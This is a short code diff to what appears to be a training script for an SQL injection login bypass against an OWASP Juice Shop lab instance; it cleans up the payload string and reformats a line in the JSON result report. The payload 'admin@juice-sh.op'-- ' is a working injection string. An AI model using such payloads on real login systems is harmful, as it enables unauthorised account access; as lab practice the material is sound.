@@ -15,7 +15,7 @@ import urllib.request
 BASE_URL = "http://juice-shop:3000"
 LOGIN_URL = f"{BASE_URL}/rest/user/login"
 PAYLOAD = {
-    "email": "admin@juice-sh.op\'-- ",
+    "email": "admin@juice-sh.op'-- ",
     "password": "training-password-invalid",
 }
 
@@ -71,7 +71,8 @@ def main() -> int:
         "target": "lab:juice-shop-01",
         "http_status": status_code,
         "scenario": "guided_sql_injection_login",
-        "authentication_success": succeeded,\n        "expected_training_identity": "admin@juice-sh.op",
+        "authentication_success": succeeded,
+        "expected_training_identity": "admin@juice-sh.op",
         "returned_identity": user_email if succeeded else None,
         "token": "[REDACTED]" if succeeded else None,
     }, ensure_ascii=False))
